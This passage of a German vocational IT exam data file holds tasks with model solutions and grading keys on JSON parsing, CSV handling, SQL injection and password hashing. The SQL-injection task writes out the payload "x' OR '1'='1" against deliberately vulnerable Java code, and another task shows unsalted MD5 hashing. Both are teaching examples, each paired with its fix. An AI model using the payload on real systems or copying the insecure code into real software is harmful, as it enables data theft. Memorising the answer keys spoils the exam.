+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 174,
+   "firma": "Teeversand Hollmann",
+   "ausgangssituation": [
+    "Der Teeversand Hollmann stellt sein Lager auf ein neues Warenwirtschaftssystem um. Ihr Programm soll Bestellungen über die REST-Schnittstelle abrufen. Die Anfrage GET /api/v2/bestellungen/4711 liefert die Antwort in Anlage 1.",
+    "Fehlt die Bestellung, antwortet der Server mit 404, ohne gültiges Token mit 401."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Antwort des Servers (JSON)",
+     "zeilen": [
+      "{",
+      "  \"id\": 4711,",
+      "  \"kunde\": {\"nr\": \"K-208\", \"name\": \"Weber\"},",
+      "  \"positionen\": [",
+      "    {\"artikel\": \"Teekanne\", \"menge\": 2, \"preis\": \"18.90\"},",
+      "    {\"artikel\": \"Teesieb\", \"menge\": 3, \"preis\": \"4.25\"},",
+      "    {\"artikel\": \"Gutschein\", \"menge\": 1, \"preis\": \"-5.00\"}",
+      "  ],",
+      "  \"versand\": null",
+      "}"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Bestellung aus einer REST-Schnittstelle verarbeiten",
+    "punkte": 25,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie den Aufbau der JSON-Antwort mit den verwendeten JSON-Datentypen."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "Die Antwort ist ein Objekt mit Schlüssel-Wert-Paaren.",
+       "id und menge sind Zahlen, nr, name, artikel und preis sind Zeichenketten.",
+       "kunde ist ein verschachteltes Objekt, positionen ist ein Array von Objekten.",
+       "versand hat den Wert null, also ist kein Wert vorhanden."
+      ],
+      "hinweise": [
+       {
+        "text": "Objekt mit Schlüssel-Wert-Paaren; Zahlen (id, menge) und Zeichenketten (nr, name, artikel, preis)",
+        "punkte": 2
+       },
+       {
+        "text": "kunde verschachteltes Objekt, positionen Array von Objekten",
+        "punkte": 2
+       },
+       {
+        "text": "versand null: kein Wert vorhanden",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie, warum die Preise als Zeichenkette übertragen werden."
+      ],
+      "punkte": 2,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 3
+      },
+      "loesung": [
+       "Zahlen in JSON werden beim Einlesen meist zu Gleitkommazahlen, als Zeichenkette bleibt der Betrag exakt und kann direkt in Decimal umgewandelt werden."
+      ],
+      "hinweise": [
+       {
+        "text": "JSON-Zahlen werden meist zu Gleitkommazahlen (Rundungsfehler)",
+        "punkte": 1
+       },
+       {
+        "text": "als Zeichenkette exakt, direkt in Decimal umwandelbar",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie in Python eine Funktion bestellsumme(antwort_text), die die Antwort einliest, die Summe aller Positionen mit Decimal berechnet, fehlende Versandkosten als 0 behandelt und bei fehlenden Pflichtfeldern eine verständliche Ausnahme auslöst."
+      ],
+      "punkte": 8,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 12
+      },
+      "loesung": [
+       "import json",
+       "from decimal import Decimal",
+       "def bestellsumme(antwort_text):",
+       "  daten = json.loads(antwort_text)",
+       "  try:",
+       "    summe = sum((Decimal(p[\"preis\"]) * p[\"menge\"] for p in daten[\"positionen\"]), Decimal(\"0\"))",
+       "  except KeyError as fehler:",
+       "    raise ValueError(f\"Pflichtfeld fehlt: {fehler}\") from fehler",
+       "  versand = daten.get(\"versand\")",
+       "  return summe + (Decimal(versand) if versand is not None else Decimal(\"0\"))"
+      ],
+      "hinweise": [
+       {
+        "text": "Antwort mit json.loads eingelesen",
+        "punkte": 1
+       },
+       {
+        "text": "Summe aus Decimal(preis) · menge über alle Positionen",
+        "punkte": 3
+       },
+       {
+        "text": "versand null wird 0",
+        "punkte": 2
+       },
+       {
+        "text": "fehlendes Pflichtfeld: verständliche Ausnahme (KeyError abgefangen)",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie, wie die Statuscodes 200, 401 und 404 im aufrufenden Code behandelt werden."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "200: Antworttext an bestellsumme übergeben.",
+       "401: Token erneuern bzw. Anmeldung anfordern, nicht endlos wiederholen.",
+       "404: Meldung, dass die Bestellnummer unbekannt ist, und Fehler protokollieren.",
+       "Ungültiges JSON löst json.JSONDecodeError aus, das ebenfalls abgefangen und gemeldet wird."
+      ],
+      "hinweise": [
+       {
+        "text": "200: Antworttext an bestellsumme übergeben",
+        "punkte": 2
+       },
+       {
+        "text": "401: Token erneuern bzw. Anmeldung anfordern, nicht endlos wiederholen",
+        "punkte": 2
+       },
+       {
+        "text": "404: Meldung, Bestellnummer unbekannt, Fehler protokollieren",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie die Rückgabe Ihrer Funktion für die gezeigte Antwort."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "€",
+       "ergebnis": 45.55,
+       "toleranz": 0.001,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "Teekanne: 2 · 18,90 € = 37,80 €",
+       "Teesieb: 3 · 4,25 € = 12,75 €",
+       "Gutschein: 1 · −5,00 € = −5,00 €",
+       "Versand null, also 0,00 €",
+       "Rückgabe: Decimal('45.55'), also 45,55 €"
+      ],
+      "hinweise": [
+       {
+        "text": "Teekanne 37,80 € und Teesieb 12,75 €",
+        "punkte": 1
+       },
+       {
+        "text": "Gutschein −5,00 € und Versand 0,00 € berücksichtigt",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u175",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 175,
+   "firma": "Spedition Harmsen",
+   "ausgangssituation": [
+    "Die Spedition Harmsen erhält täglich die Datei sendungen.csv von einem Partnerdepot (Anlage 1). Das bisherige Python-Skript steht in Anlage 2."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Datei sendungen.csv",
+     "zeilen": [
+      "sendungsnr;gewicht_kg;zone",
+      "S-1001;12,5;A",
+      "S-1002;3,0;B",
+      "S-1003;;A",
+      "S-1004;7,25;C",
+      "S-1005;abc;B",
+      "S-1006;18,0;A"
+     ]
+    },
+    {
+     "nr": "2",
+     "art": "code",
+     "titel": "Bisheriges Skript (Python)",
+     "zeilen": [
+      "summe = {}",
+      "with open(\"sendungen.csv\", encoding=\"utf-8\") as datei:",
+      "  next(datei)",
+      "  for zeile in datei:",
+      "    nr, gewicht, zone = zeile.strip().split(\";\")",
+      "    summe[zone] = summe.get(zone, 0) + float(gewicht)",
+      "print(summe)"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Sendungsdaten aus einer CSV-Datei robust einlesen",
+    "punkte": 21,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie, was beim Ausführen des Skripts mit dieser Datei passiert."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "float(\"12,5\") löst bereits in der ersten Datenzeile einen ValueError aus, weil float nur einen Punkt als Dezimaltrenner kennt.",
+       "Das Skript bricht ab, es wird nichts ausgegeben und keine Zeile verarbeitet."
+      ],
+      "hinweise": [
+       {
+        "text": "float(\"12,5\") löst schon in der ersten Datenzeile einen ValueError aus (nur Punkt als Dezimaltrenner)",
+        "punkte": 2
+       },
+       {
+        "text": "Skript bricht ab, nichts wird ausgegeben",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1",
+       "2"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "nennen",
+      "text": [
+       "Nennen Sie drei weitere Schwächen des Skripts."
+      ],
+      "punkte": 3,
+      "angaben": 3,
+      "antwort": {
+       "form": "angaben"
+      },
+      "loesung": [
+       "Leere Felder und Texte wie abc werden nicht abgefangen.",
+       "Das eigene split bricht bei Feldern mit Semikolon in Anführungszeichen, das Modul csv beachtet diese Regeln.",
+       "Ein Byte Order Mark am Dateianfang würde mit utf-8 im ersten Spaltennamen landen, utf-8-sig entfernt es."
+      ],
+      "anlagen": [
+       "2"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie das Skript neu mit dem Modul csv so, dass das deutsche Dezimalkomma verarbeitet wird, fehlerhafte Zeilen mit Zeilennummer protokolliert und übersprungen werden und das Programm weiterläuft."
+      ],
+      "punkte": 10,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 15
+      },
+      "loesung": [
+       "import csv, logging",
+       "from decimal import Decimal, InvalidOperation",
+       "summe = {}",
+       "with open(\"sendungen.csv\", encoding=\"utf-8-sig\", newline=\"\") as datei:",
+       "  leser = csv.DictReader(datei, delimiter=\";\")",
+       "  for nr, satz in enumerate(leser, start=2):",
+       "    try:",
+       "      gewicht = Decimal(satz[\"gewicht_kg\"].replace(\",\", \".\"))",
+       "    except (InvalidOperation, AttributeError):",
+       "      logging.warning(\"Zeile %d übersprungen: %s\", nr, satz)",
+       "      continue",
+       "    summe[satz[\"zone\"]] = summe.get(satz[\"zone\"], Decimal(\"0\")) + gewicht",
+       "print(summe)",
+       "DictReader greift über die Spaltennamen zu, eine geänderte Spaltenreihenfolge stört dann nicht.",
+       "Decimal liefert exakte Summen, die Ausnahme InvalidOperation fängt leere Felder und Texte ab."
+      ],
+      "hinweise": [
+       {
+        "text": "Modul csv mit Trennzeichen Semikolon (DictReader)",
+        "punkte": 2
+       },
+       {
+        "text": "Dezimalkomma ersetzt, exakte Summe (Decimal)",
+        "punkte": 2
+       },
+       {
+        "text": "fehlerhafte Zeile mit Zeilennummer protokolliert und übersprungen",
+        "punkte": 3
+       },
+       {
+        "text": "Summe je Zone gebildet",
+        "punkte": 1
+       },
+       {
+        "text": "Datei mit utf-8-sig und newline=\"\" geöffnet",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "2"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie die Gewichtssummen je Zone und die protokollierten Zeilennummern (Kopfzeile ist Zeile 1)."
+      ],
+      "punkte": 5,
+      "antwort": {
+       "form": "luecke",
+       "felder": [
+        {
+         "name": "Zone A in kg",
+         "art": "zahl",
+         "loesung": [
+          "30.5"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "Zone B in kg",
+         "art": "zahl",
+         "loesung": [
+          "3"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "Zone C in kg",
+         "art": "zahl",
+         "loesung": [
+          "7.25"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "erste protokollierte Zeile",
+         "art": "zahl",
+         "loesung": [
+          "4"
+         ],
+         "punkte": 1
+        },
+        {
+         "name": "zweite protokollierte Zeile",
+         "art": "zahl",
+         "loesung": [
+          "6"
+         ],
+         "punkte": 1
+        }
+       ]
+      },
+      "loesung": [
+       "Zone A: 12,5 + 18,0 = 30,5 kg (S-1003 ohne Gewicht übersprungen)",
+       "Zone B: 3,0 kg (S-1005 mit abc übersprungen)",
+       "Zone C: 7,25 kg",
+       "Protokolliert werden Zeile 4 (S-1003) und Zeile 6 (S-1005)."
+      ],
+      "anlagen": [
+       "1"
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u176",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 176,
+   "firma": "Stadtbibliothek Brunnfelden",
+   "ausgangssituation": [
+    "Die Stadtbibliothek Brunnfelden bietet eine Katalogsuche im Internet. Den Java-Code dazu zeigt Anlage 1, die Tabelle medien Anlage 2. Die Datenbankverbindung nutzt das Konto des Datenbankadministrators."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Katalogsuche (Java)",
+     "zeilen": [
+      "String eingabe = request.getParameter(\"autor\");",
+      "String sql = \"SELECT titel FROM medien WHERE autor = '\" + eingabe + \"'\";",
+      "ResultSet rs = verbindung.createStatement().executeQuery(sql);"
+     ]
+    },
+    {
+     "nr": "2",
+     "art": "tabelle",
+     "titel": "Tabelle medien",
+     "spalten": [
+      "id",
+      "titel",
+      "autor",
+      "ausleihbar"
+     ],
+     "zeilen": [
+      [
+       "1",
+       "Das fliegende Haus",
+       "Kesting",
+       "1"
+      ],
+      [
+       "2",
+       "Die Stadt im Nebel",
+       "Lindholm",
+       "0"
+      ],
+      [
+       "3",
+       "Pünktchen am Meer",
+       "Kesting",
+       "1"
+      ],
+      [
+       "4",
+       "Datenbanken heute",
+       "Brandt",
+       "1"
+      ],
+      [
+       "5",
+       "Sterne über Brunnfelden",
+       "Ochs",
+       "0"
+      ]
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Katalogsuche gegen SQL-Injection absichern",
+    "punkte": 23,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "ergaenzen",
+      "text": [
+       "Ermitteln Sie die entstehende SQL-Anweisung und die Anzahl der Treffer für die beiden Eingaben. Ergänzen Sie die Tabelle."
+      ],
+      "punkte": 6,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Eingabe",
+        "entstehende SQL-Anweisung",
+        "Treffer"
+       ],
+       "zeilen": [
+        [
+         "Kesting",
+         {
+          "loesung": [
+           "SELECT titel FROM medien WHERE autor = 'Kesting'"
+          ],
+          "punkte": 2
+         },
+         {
+          "loesung": [
+           "2"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "x' OR '1'='1",
+         {
+          "loesung": [
+           "SELECT titel FROM medien WHERE autor = 'x' OR '1'='1'"
+          ],
+          "punkte": 2
+         },
+         {
+          "loesung": [
+           "5"
+          ],
+          "punkte": 1
+         }
+        ]
+       ]
+      },
+      "loesung": [
+       "SELECT titel FROM medien WHERE autor = 'Kesting' liefert 2 Treffer.",
+       "SELECT titel FROM medien WHERE autor = 'x' OR '1'='1' liefert alle 5 Treffer."
+      ],
+      "anlagen": [
+       "1",
+       "2"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie die Schwachstelle."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Die Eingabe wird ungeprüft in den SQL-Text eingefügt, das Hochkomma beendet die Zeichenkette und der Angreifer ergänzt eigene Bedingungen.",
+       "Da '1'='1' immer wahr ist, gilt die Bedingung für jede Zeile, mit anderen Eingaben ließen sich auch Daten verändern oder löschen."
+      ],
+      "hinweise": [
+       {
+        "text": "Eingabe ungeprüft in den SQL-Text eingefügt, Hochkomma beendet die Zeichenkette, eigene Bedingungen",
+        "punkte": 2
+       },
+       {
+        "text": "'1'='1' immer wahr, gilt für jede Zeile; mit anderen Eingaben auch Ändern oder Löschen möglich",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie den Code der Suche neu mit einem PreparedStatement."
+      ],
+      "punkte": 5,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 9
+      },
+      "loesung": [
+       "String sql = \"SELECT titel FROM medien WHERE autor = ?\";",
+       "try (PreparedStatement ps = verbindung.prepareStatement(sql)) {",
+       "  ps.setString(1, eingabe);",
+       "  try (ResultSet rs = ps.executeQuery()) {",
+       "    while (rs.next()) treffer.add(rs.getString(\"titel\"));",
+       "  }",
+       "}",
+       "Der SQL-Text steht fest, die Eingabe wird nur als Wert an den Platzhalter gebunden und nie als SQL ausgewertet."
+      ],
+      "hinweise": [
+       {
+        "text": "fester SQL-Text mit Platzhalter ?",
+        "punkte": 2
+       },
+       {
+        "text": "Eingabe mit setString an den Platzhalter gebunden",
+        "punkte": 2
+       },
+       {
+        "text": "Ressourcen geschlossen, Treffer gelesen",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "d",
+      "operator": "ermitteln",
+      "text": [
+       "Ermitteln Sie die Trefferzahl Ihres neuen Codes für die Eingabe x' OR '1'='1."
+      ],
+      "punkte": 2,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "Treffer",
+       "ergebnis": 0,
+       "toleranz": 0,
+       "punkte_ergebnis": 1
+      },
+      "loesung": [
+       "Für die Eingabe x' OR '1'='1 wird nach einem Autor mit genau diesem Namen gesucht, es gibt 0 Treffer."
+      ],
+      "hinweise": [
+       {
+        "text": "Eingabe wird als Autorname mit genau diesem Text gesucht",
+        "punkte": 1
+       }
+      ],
+      "anlagen": [
+       "2"
+      ]
+     },
+     {
+      "nr": "e",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie drei weitere Maßnahmen, die den Schaden bei einer Schwachstelle begrenzen oder sie verhindern."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "Eigenes Datenbankkonto mit minimalen Rechten, für die Suche nur SELECT auf die Tabelle medien.",
+       "Eingaben serverseitig prüfen, zum Beispiel Länge begrenzen und nur erlaubte Zeichen zulassen.",
+       "Fehlermeldungen ohne SQL-Details an den Nutzer ausgeben und Fehler intern protokollieren.",
+       "Regelmäßige Sicherheitstests und Code-Reviews nach OWASP Top 10 durchführen."
+      ],
+      "hinweise": [
+       {
+        "text": "erste Maßnahme",
+        "punkte": 2
+       },
+       {
+        "text": "zweite Maßnahme",
+        "punkte": 2
+       },
+       {
+        "text": "dritte Maßnahme",
+        "punkte": 2
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u177",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 177,
+   "firma": "Fitnessstudio Reinholz Süd",
+   "ausgangssituation": [
+    "Das Fitnessstudio Reinholz Süd betreibt eine Mitglieder-App. Bei einer Prüfung fällt der Code zur Speicherung der Passwörter in Anlage 1 auf.",
+    "Ein Angreifer mit Grafikkarten schafft vereinfacht angenommen 10 Milliarden MD5-Berechnungen pro Sekunde. Die App verlangt Passwörter mit 8 Zeichen aus Groß- und Kleinbuchstaben und Ziffern (62 Zeichen)."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "code",
+     "titel": "Speicherung der Passwörter (Python)",
+     "zeilen": [
+      "import hashlib",
+      "def speichere(benutzer, passwort):",
+      "  h = hashlib.md5(passwort.encode()).hexdigest()",
+      "  db.execute(\"UPDATE konto SET pw = ? WHERE name = ?\", (h, benutzer))",
+      "def pruefe(benutzer, passwort):",
+      "  return hole_hash(benutzer) == hashlib.md5(passwort.encode()).hexdigest()"
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Passwörter der Mitglieder-App sicher speichern",
+    "punkte": 25,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie drei Schwächen der bestehenden Lösung."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "MD5 ist schnell und gilt als gebrochen, Angreifer probieren sehr viele Passwörter pro Sekunde.",
+       "Ohne Salt haben gleiche Passwörter den gleichen Hash, vorberechnete Tabellen (Rainbow Tables) wirken sofort.",
+       "Der Vergleich mit == bricht beim ersten Unterschied ab und kann über die Laufzeit Hinweise geben.",
+       "Die Lösung erfüllt den Stand der Technik nach DSGVO Art. 32 nicht und muss ersetzt werden."
+      ],
+      "hinweise": [
+       {
+        "text": "MD5 schnell und gebrochen, sehr viele Versuche pro Sekunde",
+        "punkte": 2
+       },
+       {
+        "text": "ohne Salt gleicher Hash bei gleichem Passwort, Rainbow Tables wirken",
+        "punkte": 2
+       },
+       {
+        "text": "Vergleich mit == bricht beim ersten Unterschied ab, Laufzeit verrät Hinweise",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erstellen",
+      "text": [
+       "Erstellen Sie speichere und pruefe neu in Python mit einem zufälligen Salt und einem langsamen Verfahren aus der Standardbibliothek (PBKDF2 mit SHA-256, 600 000 Runden)."
+      ],
+      "punkte": 8,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 14
+      },
+      "loesung": [
+       "import hashlib, hmac, os",
+       "RUNDEN = 600_000",
+       "def speichere(benutzer, passwort):",
+       "  salt = os.urandom(16)",
+       "  h = hashlib.pbkdf2_hmac(\"sha256\", passwort.encode(\"utf-8\"), salt, RUNDEN)",
+       "  wert = f\"pbkdf2_sha256${RUNDEN}${salt.hex()}${h.hex()}\"",
+       "  db.execute(\"UPDATE konto SET pw = ? WHERE name = ?\", (wert, benutzer))",
+       "def pruefe(benutzer, passwort):",
+       "  _, runden, salt, soll = hole_hash(benutzer).split(\"$\")",
+       "  ist = hashlib.pbkdf2_hmac(\"sha256\", passwort.encode(\"utf-8\"), bytes.fromhex(salt), int(runden))",
+       "  return hmac.compare_digest(ist.hex(), soll)",
+       "Mit einer geprüften Bibliothek wäre auch Argon2id oder bcrypt eine gute Wahl."
+      ],
+      "hinweise": [
+       {
+        "text": "zufälliger Salt je Konto (os.urandom)",
+        "punkte": 2
+       },
+       {
+        "text": "pbkdf2_hmac mit sha256 und 600 000 Runden",
+        "punkte": 2
+       },
+       {
+        "text": "Verfahren, Runden, Salt und Hash zusammen gespeichert",
+        "punkte": 2
+       },
+       {
+        "text": "pruefe rechnet mit gespeichertem Salt nach, Vergleich mit hmac.compare_digest",
+        "punkte": 2
+       }
+      ],
+      "anlagen": [
+       "1"
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "beschreiben",
+      "text": [
+       "Beschreiben Sie, was in der Datenbank gespeichert wird."
+      ],
+      "punkte": 3,
+      "angaben": 1,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 4
+      },
+      "loesung": [
+       "In der Datenbank stehen Verfahren, Rundenzahl, Salt und Hash, nie das Passwort selbst.",
+       "Durch die gespeicherte Rundenzahl kann sie später erhöht werden, beim nächsten Anmelden wird der Hash neu berechnet."
+      ],
+      "hinweise": [
+       {
+        "text": "Verfahren, Rundenzahl, Salt und Hash, nie das Passwort",
+        "punkte": 2
+       },
+       {
+        "text": "Rundenzahl später erhöhbar, Hash beim nächsten Anmelden neu",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "da",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie, wie viele Stunden das Durchprobieren aller Passwörter mit MD5 dauert."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "h",
+       "ergebnis": 6.07,
+       "toleranz": 0.05,
+       "punkte_ergebnis": 2
+      },
+      "loesung": [
+       "Anzahl Passwörter: 62 hoch 8 = 218 340 105 584 896",
+       "MD5: 218 340 105 584 896 / 10 000 000 000 = 21 834 s, also etwa 6,1 Stunden"
+      ],
+      "hinweise": [
+       {
+        "text": "62 hoch 8 = 218 340 105 584 896 Passwörter",
+        "punkte": 1
+       },
+       {
+        "text": "Teilung durch 10 Milliarden je Sekunde, Umrechnung in Stunden",
+        "punkte": 1
+       }
+      ]
+     },
+     {
+      "nr": "db",
+      "operator": "berechnen",
+      "text": [
+       "Berechnen Sie, wie viele Jahre es dauert, wenn jeder Versuch 600 000-mal so teuer ist (Jahr mit 365 Tagen)."
+      ],
+      "punkte": 4,
+      "antwort": {
+       "form": "rechnen",
+       "einheit": "Jahre",
+       "ergebnis": 415,
+       "toleranz": 1,
+       "ersatz_ergebnis": 380.52,
+       "punkte_ergebnis": 2
+      },
+      "ersatzwert": {
+       "bezug": "1da",
+       "text": "Rechnen Sie, falls Sie in da) kein Ergebnis haben, mit 20 000 s für MD5."
+      },
+      "loesung": [
+       "PBKDF2: 21 834 s · 600 000 = etwa 13,1 Milliarden s",
+       "13 100 406 335 s / 3 600 / 24 / 365 = etwa 415 Jahre",
+       "Das langsame Verfahren macht das vollständige Durchprobieren praktisch unmöglich."
+      ],
+      "hinweise": [
+       {
+        "text": "21 834 s · 600 000 = etwa 13,1 Milliarden s",
+        "punkte": 1
+       },
+       {
+        "text": "Umrechnung in Jahre",
+        "punkte": 1
+       }
+      ]
+     }
+    ]
+   }
+  },
+  {
+   "kennung": "ae_b2_u178",
+   "fachrichtung": "ae",
+   "bereich": "b2",
+   "thema": "Programmcode und Programmiersprache",
+   "herkunft": 178,
+   "firma": "Gärtnerei Weidemann",
+   "ausgangssituation": [
+    "Die Gärtnerei Weidemann lässt ein System zur Bewässerung ihrer Gewächshäuser entwickeln. Es besteht aus drei Teilen: (1) Firmware für Sensorknoten mit Mikrocontroller (64 KB RAM, kein Betriebssystem, Batteriebetrieb), (2) Webportal-Backend, das Messwerte speichert, Regeln verwaltet und eine REST-Schnittstelle bietet, (3) Auswertung der Messdaten mit Diagrammen als schneller Prototyp für die Betriebsleitung.",
+    "Für das Backend bewertet das Team drei Sprachen (Anlage 1, Punkte 1 bis 5, 5 ist am besten)."
+   ],
+   "anlagen": [
+    {
+     "nr": "1",
+     "art": "tabelle",
+     "titel": "Bewertung der Sprachen für das Backend",
+     "spalten": [
+      "Kriterium",
+      "Gewicht",
+      "Java",
+      "C#",
+      "Python"
+     ],
+     "zeilen": [
+      [
+       "Kenntnisse im Team",
+       "40 %",
+       "4",
+       "5",
+       "3"
+      ],
+      [
+       "Bibliotheken",
+       "25 %",
+       "5",
+       "4",
+       "5"
+      ],
+      [
+       "Leistung",
+       "20 %",
+       "4",
+       "4",
+       "2"
+      ],
+      [
+       "Betrieb unter Linux",
+       "15 %",
+       "5",
+       "3",
+       "5"
+      ]
+     ]
+    }
+   ],
+   "aufgabe": {
+    "titel": "Programmiersprachen für eine Bewässerungssteuerung auswählen",
+    "punkte": 22,
+    "einleitung": [],
+    "teile": [
+     {
+      "nr": "a",
+      "operator": "begruenden",
+      "text": [
+       "Wählen Sie für die Firmware (1) und den Prototyp (3) jeweils eine geeignete Programmiersprache und begründen Sie die Wahl."
+      ],
+      "punkte": 6,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 7
+      },
+      "loesung": [
+       "(1) C (oder C++, Rust): wird in Maschinencode übersetzt, braucht wenig Speicher und keine Laufzeitumgebung und erlaubt direkten Zugriff auf die Hardware.",
+       "(3) Python: kurze Entwicklungszeit, viele Bibliotheken für Datenanalyse und Diagramme, Laufzeit spielt beim Prototyp kaum eine Rolle.",
+       "(2) Java oder C#: statisch typisiert, ausgereifte Frameworks für REST und Datenbanken, gute Wartbarkeit im Team."
+      ],
+      "hinweise": [
+       {
+        "text": "(1) C, C++ oder Rust gewählt",
+        "punkte": 1
+       },
+       {
+        "text": "Maschinencode, wenig Speicher, keine Laufzeitumgebung, direkter Hardwarezugriff",
+        "punkte": 2
+       },
+       {
+        "text": "(3) Python gewählt",
+        "punkte": 1
+       },
+       {
+        "text": "kurze Entwicklungszeit, viele Bibliotheken für Datenanalyse und Diagramme",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "b",
+      "operator": "erlaeutern",
+      "text": [
+       "Erläutern Sie die Unterschiede kompiliert gegenüber interpretiert bzw. JIT."
+      ],
+      "punkte": 4,
+      "angaben": 2,
+      "antwort": {
+       "form": "zeilen",
+       "zeilen": 5
+      },
+      "loesung": [
+       "Kompiliert: Der Quelltext wird vor dem Start vollständig übersetzt, Fehler im Typsystem fallen früh auf.",
+       "Interpretiert: Der Code wird zur Laufzeit Schritt für Schritt ausgeführt, das erleichtert schnelle Änderungen.",
+       "JIT: Java und C# übersetzen in Bytecode bzw. IL, eine virtuelle Maschine übersetzt diesen zur Laufzeit in Maschinencode."
+      ],
+      "hinweise": [
+       {
+        "text": "kompiliert: vor dem Start vollständig übersetzt, Fehler früh",
+        "punkte": 1
+       },
+       {
+        "text": "interpretiert: zur Laufzeit Schritt für Schritt",
+        "punkte": 1
+       },
+       {
+        "text": "JIT: Bytecode bzw. IL wird zur Laufzeit von der virtuellen Maschine in Maschinencode übersetzt (Java, C#)",
+        "punkte": 2
+       }
+      ]
+     },
+     {
+      "nr": "c",
+      "operator": "ergaenzen",
+      "text": [
+       "Ordnen Sie Java, C# und Python nach der Typisierung ein. Ergänzen Sie die Tabelle."
+      ],
+      "punkte": 3,
+      "antwort": {
+       "form": "tabelle",
+       "spalten": [
+        "Sprache",
+        "Typisierung"
+       ],
+       "zeilen": [
+        [
+         "Java",
+         {
+          "loesung": [
+           "statisch",
+           "statisch typisiert"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "C#",
+         {
+          "loesung": [
+           "statisch",
+           "statisch typisiert"
+          ],
+          "punkte": 1
+         }
+        ],
+        [
+         "Python",
+         {
